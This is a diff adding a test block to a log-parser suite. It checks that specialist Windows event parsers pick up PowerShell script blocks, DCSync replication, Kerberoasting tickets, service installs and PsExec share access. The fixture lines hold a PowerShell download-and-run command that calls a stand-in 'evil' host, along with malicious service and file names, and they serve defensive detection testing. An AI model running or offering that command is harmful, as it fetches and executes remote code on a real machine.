@@ -249,6 +249,61 @@ const covered = new Set<string>();
   if (uniq.length === 0) console.log(`  ✓ ${tested} escaped-key mutations: routing identical to the plain line`);
 }
 
+// ── 2e. Windows: a specialist parser must not be shadowed by the generic one ──
+{
+  console.log("\n=== windows: specialist parsers are reachable; payload fields survive ===");
+  // Dispatch is source-ordered and parseWindowsEventLog sits near the TOP of the
+  // chain, claiming ANY line with a recognizable EventID. Every richer Windows
+  // parser is defined THOUSANDS of lines later, so for text/XML input they were
+  // structurally unreachable: a 4104 arrived as a flat info-level
+  // "Windows Event 4104" with the deobfuscated script body discarded, and a 4662
+  // carrying the DS-Replication-Get-Changes GUID — DCSync, the highest-fidelity
+  // AD credential-theft signal there is — arrived indistinguishable from routine
+  // directory access. These assert the payload field, not the wording.
+  const T = "2026-07-30T11:22:33Z";
+  const cases: Array<{ name: string; line: string; want: RegExp; parser?: RegExp; level?: string }> = [
+    { name: "4104 script block (XML/WEF)",
+      line: `<Event><System><Provider Name="Microsoft-Windows-PowerShell"/><EventID>4104</EventID><TimeCreated SystemTime="${T}"/><Computer>WS01</Computer></System><EventData><Data Name="ScriptBlockText">IEX (New-Object Net.WebClient).DownloadString('http://evil/x.ps1')</Data></EventData></Event>`,
+      want: /DownloadString/, parser: /PowerShell/i, level: "error" },
+    { name: "4104 script block (key=value)",
+      line: `EventID=4104 Computer=WS01 TimeCreated=${T} PowerShell Path=C:\\x.ps1 ScriptBlockText=IEX (New-Object Net.WebClient).DownloadString('http://evil/x.ps1') UserName=CORP\\jdoe`,
+      want: /DownloadString/, parser: /PowerShell/i, level: "error" },
+    { name: "4662 DCSync replication GUID",
+      line: `EventID=4662 Computer=DC01 TimeCreated=${T} SubjectUserName=svc_bkp ObjectType=domainDNS Properties={1131f6aa-9c07-11d1-f79f-00c04fc2dcd2} AccessMask=0x100`,
+      want: /DCSYNC/i, level: "error" },
+    { name: "4624 LogonType",
+      line: `EventID=4624 Computer=WS01 TimeCreated=${T} TargetUserName=svc_sql LogonType=3 IpAddress=10.0.0.9 IpPort=49871`,
+      want: /logonType=3/ },
+    { name: "4625 SubStatus (real failure reason)",
+      line: `EventID=4625 Computer=WS01 TimeCreated=${T} TargetUserName=admin LogonType=3 Status=0xC000006D SubStatus=0xC000006A IpAddress=10.0.0.5`,
+      want: /subStatus=0xC000006A/ },
+    { name: "4769 Kerberoasting RC4 ticket",
+      line: `EventID=4769 Computer=DC01 TimeCreated=${T} TargetUserName=svc_sql ServiceName=MSSQLSvc/db01 TicketEncryptionType=0x17 IpAddress=10.0.0.9`,
+      want: /ticketEncryption=0x17/ },
+    { name: "7045 service image path",
+      line: `EventID=7045 Computer=WS01 TimeCreated=${T} ServiceName=EvilSvc ImagePath=C:\\Windows\\Temp\\payload.exe ServiceStartType=auto`,
+      want: /payload\.exe/ },
+    { name: "5145 SMB relative target",
+      line: `EventID=5145 Computer=FS01 TimeCreated=${T} SubjectUserName=jdoe ShareName=\\\\*\\ADMIN$ RelativeTargetName=PSEXESVC.exe AccessMask=0x100180`,
+      want: /PSEXESVC\.exe/ },
+  ];
+  const bad: string[] = [];
+  for (const c of cases) {
+    let r: any; try { r = parseLogLine(c.line); } catch (e: any) { bad.push(`${c.name}: THROW ${e?.message}`); continue; }
+    if (!r) { bad.push(`${c.name}: not claimed`); continue; }
+    if (!c.want.test(String(r.message))) bad.push(`${c.name}: payload missing from message — ${String(r.message).slice(0, 90)}`);
+    if (c.parser && !c.parser.test(String(r.parserUsed))) bad.push(`${c.name}: claimed by ${r.parserUsed}, specialist shadowed`);
+    if (c.level && r.level !== c.level) bad.push(`${c.name}: level=${r.level}, want ${c.level}`);
+    // The event's own time must survive — a specialist that stamps new Date()
+    // makes a replayed backlog look like it all happened at ingest.
+    const ms = r.timestamp instanceof Date ? r.timestamp.getTime() : NaN;
+    if (!Number.isFinite(ms) || Math.abs(ms - Date.parse(T)) > 1000) bad.push(`${c.name}: event time lost (${r.timestamp})`);
+  }
+  ok(bad.length === 0,
+    `${cases.length} Windows events: specialist reachable, payload field and event time survive${bad.length ? " — " + bad.slice(0, 5).join("; ") : ""}`);
+  if (bad.length === 0) console.log(`  ✓ ${cases.length} Windows events keep the field their detection keys on`);
+}
+
 // ── 1b. Numeric-field fuzz: a bad port value never yields a NaN/out-of-range port ──
 {
   console.log("\n=== numeric-field fuzz: no parser emits a NaN or out-of-range port ===");
